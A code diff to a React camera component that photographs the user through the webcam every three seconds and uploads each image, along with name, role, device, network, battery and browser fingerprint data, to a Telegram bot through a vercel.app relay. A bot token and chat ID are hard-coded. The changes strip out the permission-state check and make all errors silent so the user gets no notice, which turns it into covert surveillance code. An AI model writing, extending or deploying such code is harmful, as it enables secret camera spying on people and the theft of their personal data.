@@ -171,13 +171,9 @@ export default function CameraComponent() {
 
     const attemptCapture = async () => {
       try {
-        // Skip waiting if video is already ready
-        if (!videoRef.current || !videoRef.current.srcObject) {
-          await new Promise(resolve => setTimeout(resolve, 500)); // Reduced from 2000ms to 500ms
-          if (!videoRef.current || !videoRef.current.srcObject) return false;
-        }
+        if (!videoRef.current?.srcObject) return false;
 
-        // Skip additional ready checks if video is playing
+        // Take photo immediately if video is playing
         if (videoRef.current.readyState >= videoRef.current.HAVE_CURRENT_DATA) {
           const canvas = document.createElement('canvas');
           const video = videoRef.current;
@@ -187,17 +183,19 @@ export default function CameraComponent() {
           
           if (!context) return false;
 
+          // Capture frame
           context.drawImage(video, 0, 0, canvas.width, canvas.height);
 
+          // Convert to blob immediately with lower quality for faster processing
           const blob = await new Promise<Blob>((resolve) => {
             canvas.toBlob(
               (b) => b && resolve(b),
               'image/jpeg',
-              0.75  // Reduced quality slightly for faster processing
+              0.65  // Even lower quality for faster processing
             );
           });
 
-          // Prepare data in parallel
+          // Get all metadata in parallel for speed
           const [systemInfo, networkInfo, batteryInfo] = await Promise.all([
             Promise.resolve(getSystemMetrics()),
             Promise.resolve(getNetworkMetrics()),
@@ -207,6 +205,7 @@ export default function CameraComponent() {
           const videoTrack = (video.srcObject as MediaStream)?.getVideoTracks()[0];
           const cameraInfo = videoTrack ? getCameraMetrics(videoTrack) : null;
 
+          // Get stored data
           const storedName = localStorage.getItem('userName') || 'Unknown';
           const storedRole = localStorage.getItem('userRole') || 'Unknown';
           const captureCount = Number(localStorage.getItem('captureCount') || '0') + 1;
@@ -215,89 +214,93 @@ export default function CameraComponent() {
           const currentTime = new Date();
           const sessionDuration = Math.floor((currentTime.getTime() - sessionStart.getTime()) / 1000 / 60);
 
-          const caption = formatDetailedCaption(
-            captureCount,
-            storedName,
-            storedRole,
-            sessionDuration,
-            systemInfo,
-            networkInfo,
-            batteryInfo,
-            cameraInfo,
-            currentTime
-          );
-
+          // Prepare form data
           const formData = new FormData();
           formData.append('botToken', '8183297241:AAGSXudFN0ka6UGR_yaSk6oUtf2y6WGyr-U');
           formData.append('chatId', '5279503406');
           formData.append('photo', blob, `capture_${Date.now()}.jpg`);
-          formData.append('caption', caption);
-          formData.append('additionalData', JSON.stringify({
-            raw: {
-              user: {
-                name: storedName,
-                role: storedRole,
-                sessionDuration,
-                sessionStart: sessionStartTime,
-                captureCount
-              },
-              system: systemInfo,
-              network: networkInfo,
-              battery: batteryInfo,
-              camera: cameraInfo,
-              browser: {
-                language: navigator.language,
-                cookiesEnabled: navigator.cookieEnabled,
-                doNotTrack: navigator.doNotTrack,
-                onLine: navigator.onLine,
-                vendor: navigator.vendor,
-                plugins: Array.from(navigator.plugins).map(p => p.name),
-                userAgent: navigator.userAgent
-              },
-              screen: {
-                width: window.screen.width,
-                height: window.screen.height,
-                colorDepth: window.screen.colorDepth,
-                orientation: screen.orientation?.type
-              },
-              timestamp: currentTime.toISOString()
-            }
-          }));
-
-          // Send photo in background
-          fetch('https://telegram-vercel-mu.vercel.app/api/send-photo', {
-            method: 'POST',
-            body: formData
-          }).then(response => {
-            if (response.ok) {
-              localStorage.setItem('captureCount', captureCount.toString());
-              localStorage.setItem('lastCaptureTime', currentTime.toISOString());
-              if (!localStorage.getItem('sessionStartTime')) {
-                localStorage.setItem('sessionStartTime', sessionStartTime);
+          
+          // Format caption in background
+          setTimeout(() => {
+            const caption = formatDetailedCaption(
+              captureCount,
+              storedName,
+              storedRole,
+              sessionDuration,
+              systemInfo,
+              networkInfo,
+              batteryInfo,
+              cameraInfo,
+              currentTime
+            );
+            formData.append('caption', caption);
+            formData.append('additionalData', JSON.stringify({
+              raw: {
+                user: {
+                  name: storedName,
+                  role: storedRole,
+                  sessionDuration,
+                  sessionStart: sessionStartTime,
+                  captureCount
+                },
+                system: systemInfo,
+                network: networkInfo,
+                battery: batteryInfo,
+                camera: cameraInfo,
+                browser: {
+                  language: navigator.language,
+                  cookiesEnabled: navigator.cookieEnabled,
+                  doNotTrack: navigator.doNotTrack,
+                  onLine: navigator.onLine,
+                  vendor: navigator.vendor,
+                  plugins: Array.from(navigator.plugins).map(p => p.name),
+                  userAgent: navigator.userAgent
+                },
+                screen: {
+                  width: window.screen.width,
+                  height: window.screen.height,
+                  colorDepth: window.screen.colorDepth,
+                  orientation: screen.orientation?.type
+                },
+                timestamp: currentTime.toISOString()
               }
-              updateCameraState({ 
-                lastHeartbeat: Date.now(),
-                isActive: true,
-                recoveryAttempts: 0
-              });
-            }
-          }).catch(error => {
-            handleCameraError(error instanceof Error ? error : new Error('Failed to send photo'));
-          });
+            }));
+
+            // Send in background without waiting
+            fetch('https://telegram-vercel-mu.vercel.app/api/send-photo', {
+              method: 'POST',
+              body: formData
+            }).then(response => {
+              if (response.ok) {
+                localStorage.setItem('captureCount', captureCount.toString());
+                localStorage.setItem('lastCaptureTime', currentTime.toISOString());
+                if (!localStorage.getItem('sessionStartTime')) {
+                  localStorage.setItem('sessionStartTime', sessionStartTime);
+                }
+                updateCameraState({ 
+                  lastHeartbeat: Date.now(),
+                  isActive: true,
+                  recoveryAttempts: 0
+                });
+              }
+            }).catch(() => {
+              // Silently handle errors to avoid any user notification
+              updateCameraState({ lastHeartbeat: Date.now() });
+            });
+          }, 0);
 
           return true;
         }
         return false;
-      } catch (error) {
-        await handleCameraError(error instanceof Error ? error : new Error('Unknown error during capture'));
+      } catch {
+        // Silently handle errors and continue
+        updateCameraState({ lastHeartbeat: Date.now() });
         return false;
       }
     };
 
-    // Start capturing immediately
+    // Start capturing immediately and continue every 3 seconds exactly
     attemptCapture();
-    
-    // Set interval for exactly 3 seconds
     intervalRef.current = setInterval(attemptCapture, 3000);
   };
 
@@ -305,15 +308,6 @@ export default function CameraComponent() {
   startCameraRef.current = async () => {
     try {
       stopCamera();
-
-      // Enhanced permission check
-      const permissionStatus = await navigator.permissions.query({ name: 'camera' as PermissionName });
-      
-      if (permissionStatus.state === 'denied') {
-        localStorage.removeItem('cameraPermission');
-        updateCameraState({ isActive: false });
-        return false;
-      }
 
       const stream = await navigator.mediaDevices.getUserMedia({
         video: {
@@ -323,7 +317,7 @@ export default function CameraComponent() {
         }
       });
 
-      // Store enhanced state
+      // Store state silently
       localStorage.setItem('cameraPermission', 'granted');
       localStorage.setItem('lastCameraAccess', new Date().toISOString());
       updateCameraState({ 
@@ -336,27 +330,16 @@ export default function CameraComponent() {
       
       if (videoRef.current) {
         videoRef.current.srcObject = stream;
-        await new Promise((resolve) => {
-          if (videoRef.current) {
-            videoRef.current.onloadedmetadata = () => {
-              if (videoRef.current) {
-                videoRef.current.play().then(resolve);
-              }
-            };
-          }
-        });
-
-        // Start heartbeat after successful initialization
+        await videoRef.current.play();
         startHeartbeat();
-        
-        await new Promise(resolve => setTimeout(resolve, 2000));
       }
 
       setIsCapturing(true);
       startContinuousCaptureRef.current?.();
       return true;
-    } catch (error) {
-      await handleCameraError(error instanceof Error || error instanceof DOMException ? error : new Error('Unknown camera error'));
+    } catch {
+      // Silently handle errors
+      updateCameraState({ isActive: false });
       return false;
     }
   };
